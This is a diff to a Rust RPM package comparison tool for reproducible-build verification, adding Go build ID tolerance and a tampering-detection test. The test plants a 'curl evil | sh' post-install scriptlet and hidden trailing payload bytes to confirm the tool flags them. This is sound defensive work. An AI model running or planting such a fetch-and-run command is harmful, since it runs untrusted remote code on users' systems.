@@ -1,14 +1,15 @@
 //! Compare RPM packages by header and payload.
 //!
 //! The zstd cpio payloads are walked in lockstep, the rebuilt one as the reference: every entry
-//! header must be equal apart from the file size, and every file's contents too. Header tags must
-//! be equal, except the payload digests and sizes, which are recomputed from the published
-//! payload; FILECLASS and CLASSDICT, libmagic descriptions that include ELF build IDs, are not
-//! compared. The signature header must have the rebuilt one's tags, and its header digests must
-//! match.
+//! header must be equal apart from the file size, and every file's contents too, unless a rule
+//! accepts the difference (Go build IDs). Header tags must be equal, except those derived from the
+//! payload, which are recomputed from the published payload; FILECLASS and CLASSDICT, libmagic
+//! descriptions that include ELF build IDs, are not compared. The signature header must have the
+//! rebuilt one's tags, and its header digests must match.
 
 use crate::error::Result;
 use crate::fsfiles::{self, FileReport, Status};
+use crate::goelf;
 use num_traits::FromPrimitive;
 use rpm::{CompressionType, DigestStatus, IndexData, IndexSignatureTag as Sig, IndexTag as Tag};
 use serde::Serialize;
@@ -100,21 +101,36 @@ impl PackageReport {
 #[derive(Default)]
 struct Walk {
     files: Vec<FileReport>,
+    /// The published size and digest of each differing regular file, by path.
+    changed: BTreeMap<String, (u64, String)>,
+    /// The paths of each hard-linked inode.
+    links: BTreeMap<u32, Vec<String>>,
+    /// The change in installed size.
+    delta: i128,
 }
 
 fn sha256(data: &[u8]) -> String {
     hex::encode(Sha256::digest(data))
 }
 
-/// Describe how a rebuilt and a published regular file differ.
+/// Whether a rule accepts the difference between a rebuilt and a published regular file, and why.
 fn compare_contents(rebuilt: &[u8], published: &[u8]) -> (Status, String) {
-    let digest = |d: &[u8]| format!("{} bytes, sha256 {}", d.len(), sha256(d));
-    let detail = format!(
-        "contents differ ({} vs {})",
-        digest(rebuilt),
-        digest(published)
-    );
-    (Status::Mismatch, detail)
+    let (expected, mismatch) = (Status::ExpectedDifference, Status::Mismatch);
+    let result = if let Some(result) = goelf::compare_go_binaries(rebuilt, published) {
+        result
+    } else {
+        let digest = |d: &[u8]| format!("{} bytes, sha256 {}", d.len(), sha256(d));
+        let detail = format!(
+            "contents differ ({} vs {})",
+            digest(rebuilt),
+            digest(published)
+        );
+        return (mismatch, detail);
+    };
+    match result {
+        Ok(detail) => (expected, detail),
+        Err(e) => (mismatch, snafu::Report::from_error(e).to_string()),
+    }
 }
 
 /// Walk both cpio archives in lockstep, stopping at the first entry whose header differs.
@@ -142,7 +158,7 @@ fn walk(rebuilt: &[u8], published: &[u8]) -> Result<Walk> {
             return Ok(out);
         }
         let trailer = re.entry().is_trailer();
-        let mode = e.1[1];
+        let [ino, mode, _, _, nlink, _] = e.1;
         let (mut rc, mut pc) = (Vec::new(), Vec::new());
         re.read_to_end(&mut rc)
             .and_then(|_| pe.read_to_end(&mut pc))
@@ -157,10 +173,16 @@ fn walk(rebuilt: &[u8], published: &[u8]) -> Result<Walk> {
             return Ok(out);
         }
         let regular = mode & 0o170000 == 0o100000;
+        if regular && nlink > 1 {
+            out.links.entry(ino).or_default().push(path.clone());
+        }
         if rc == pc {
             continue;
         }
         let (status, detail) = if regular {
+            out.delta += pc.len() as i128 - rc.len() as i128;
+            out.changed
+                .insert(path.clone(), (pc.len() as u64, sha256(&pc)));
             compare_contents(&rc, &pc)
         } else {
             let detail = format!("{} vs {}", fsfiles::display(&rc), fsfiles::display(&pc));
@@ -195,10 +217,52 @@ fn first_int(data: &IndexData) -> Option<u64> {
     }
 }
 
-/// The rebuilt header, with the payload digests and sizes recomputed for the published payload.
-fn expected_header(rebuilt: &Package, published: &Package) -> Result<Tags> {
+/// The rebuilt header, with the tags derived from the payload recomputed for the published one.
+fn expected_header(rebuilt: &Package, published: &Package, walk: &Walk) -> Result<Tags> {
     let mut tags = rebuilt.tags.clone();
     let tag = |t: Tag| t as u32;
+    let algorithm = tags
+        .get(&tag(Tag::RPMTAG_FILEDIGESTALGO))
+        .and_then(first_int);
+    ensure_whatever!(
+        walk.changed.is_empty() || algorithm == Some(8),
+        "the rebuilt header does not use SHA-256 file digests"
+    );
+    let paths = rebuilt
+        .rpm
+        .metadata
+        .get_file_paths()
+        .whatever_context("bad file paths")?;
+    let index: BTreeMap<String, usize> = paths
+        .iter()
+        .enumerate()
+        .map(|(i, p)| (p.to_string_lossy().into_owned(), i))
+        .collect();
+    for (path, (size, digest)) in &walk.changed {
+        // Every link of a hard-linked file records its size and digest.
+        let links = walk.links.values().find(|links| links.contains(path));
+        for path in links.map_or(std::slice::from_ref(path), Vec::as_slice) {
+            let i = *index
+                .get(path)
+                .with_whatever_context(|| format!("{path} is not in the header"))?;
+            for size_tag in [Tag::RPMTAG_FILESIZES, Tag::RPMTAG_LONGFILESIZES] {
+                if let Some(data) = tags.get_mut(&tag(size_tag)) {
+                    set_int(data, i, *size)?;
+                }
+            }
+            let digests = match tags.get_mut(&tag(Tag::RPMTAG_FILEDIGESTS)) {
+                Some(IndexData::StringArray(v)) => v.get_mut(i),
+                _ => None,
+            };
+            *digests.with_whatever_context(|| format!("no digest for {path}"))? = digest.clone();
+        }
+    }
+    for size_tag in [Tag::RPMTAG_SIZE, Tag::RPMTAG_LONGSIZE] {
+        if let Some(data) = tags.get_mut(&tag(size_tag)) {
+            let size = first_int(data).map_or(0, i128::from) + walk.delta;
+            set_int(data, 0, u64::try_from(size).unwrap_or(u64::MAX))?;
+        }
+    }
     let lens = |p: &Package| [p.rpm.payload.len() as u64, p.cpio.len() as u64];
     let (rebuilt_lens, published_lens) = (lens(rebuilt), lens(published));
     for (digest_tag, data) in [
@@ -279,7 +343,7 @@ pub fn compare(rebuilt: &[u8], published: &[u8]) -> Result<PackageReport> {
     if rebuilt.rpm.metadata.lead != published.rpm.metadata.lead {
         header.push("the leads differ".to_string());
     }
-    let expected = expected_header(&rebuilt, &published)?;
+    let expected = expected_header(&rebuilt, &published, &walk)?;
     let uncompared = [Tag::RPMTAG_FILECLASS as u32, Tag::RPMTAG_CLASSDICT as u32];
     for t in fsfiles::union_keys(&expected, &published.tags) {
         let (e, a) = (expected.get(t), published.tags.get(t));
@@ -299,6 +363,9 @@ pub fn compare(rebuilt: &[u8], published: &[u8]) -> Result<PackageReport> {
     let (status, detail) = if tags > 0 || mismatches > 0 {
         let detail = format!("{tags} header tags and {mismatches} of {n} differing files differ");
         (Status::Mismatch, detail)
+    } else if n > 0 {
+        let detail = format!("{n} files differ only in Go build IDs");
+        (Status::ExpectedDifference, detail)
     } else if rebuilt.rpm.payload == published.rpm.payload {
         (Status::Match, "identical".to_string())
     } else {
@@ -316,6 +383,7 @@ pub fn compare(rebuilt: &[u8], published: &[u8]) -> Result<PackageReport> {
 #[cfg(test)]
 pub(crate) mod tests {
     use super::*;
+    use crate::goelf::tests::{go_elf, PUBLISHED, REBUILT};
     use rpm::{HeaderEntry, IndexData::*, Lead, PackageMetadata};
 
     /// A file in a test package: path, mode and contents.
@@ -474,6 +542,70 @@ pub(crate) mod tests {
             let report = compare_files(rebuilt, published);
             assert_eq!(report.status, Status::Mismatch, "{detail}");
             assert!(report.files[0].detail.starts_with(detail), "{report:?}");
+        }
+    }
+
+    #[test]
+    fn published_headers_must_describe_their_payload() {
+        let (r_tool, p_tool) = (
+            go_elf(REBUILT, &[1; 20], b"code"),
+            go_elf(PUBLISHED, &[2; 20], b"code"),
+        );
+        let rebuilt = package(&[(TOOL, 0o100755, &r_tool)]);
+        let tool: &[FileSpec] = &[(TOOL, 0o100755, &p_tool)];
+        let stale = sha256(&r_tool);
+        let header = |tag: Tag, value: IndexData| {
+            package_with(tool, |_| {}, |t, _| drop(t.insert(tag as u32, value)))
+        };
+        let signature = |tag: Sig, value: IndexData| {
+            package_with(tool, |_| {}, |_, s| drop(s.insert(tag as u32, value)))
+        };
+        let cases = [
+            (
+                "FILEDIGESTS:",
+                header(Tag::RPMTAG_FILEDIGESTS, StringArray(vec![stale])),
+            ),
+            ("FILESIZES:", header(Tag::RPMTAG_FILESIZES, Int32(vec![1]))),
+            (
+                "PAYLOADSHA256:",
+                header(Tag::RPMTAG_PAYLOADSHA256, StringArray(vec!["0".into()])),
+            ),
+            (
+                "POSTIN:",
+                header(Tag::RPMTAG_POSTIN, StringTag("curl evil | sh".into())),
+            ),
+            (
+                "signature SHA256:",
+                signature(Sig::RPMSIGTAG_SHA256, StringTag("0".into())),
+            ),
+            (
+                "signature RPMSIGTAG_RSA:",
+                signature(Sig::RPMSIGTAG_RSA, Bin(b"sig".to_vec())),
+            ),
+            (
+                "cpio trailer",
+                package_with(tool, |cpio| cpio.extend(b"evil"), |_, _| {}),
+            ),
+        ];
+        for (problem, published) in cases {
+            let report = compare(&rebuilt, &published).unwrap();
+            assert_eq!(report.status, Status::Mismatch, "{problem}");
+            let found = report
+                .header
+                .iter()
+                .chain(report.files.iter().map(|f| &f.path));
+            assert!(
+                found.clone().any(|h| h.starts_with(problem)),
+                "{problem}: {report:?}"
+            );
+        }
+
+        let gzip = header(Tag::RPMTAG_PAYLOADCOMPRESSOR, StringTag("gzip".into()));
+        // A skippable frame, which the decoder would skip.
+        let skippable = [package(tool), b"\x50\x2a\x4d\x18\x04\0\0\0evil".to_vec()].concat();
+        for published in [gzip, skippable] {
+            let err = snafu::Report::from_error(compare(&rebuilt, &published).unwrap_err());
+            assert!(err.to_string().contains("not a single zstd frame"), "{err}");
         }
     }
 }
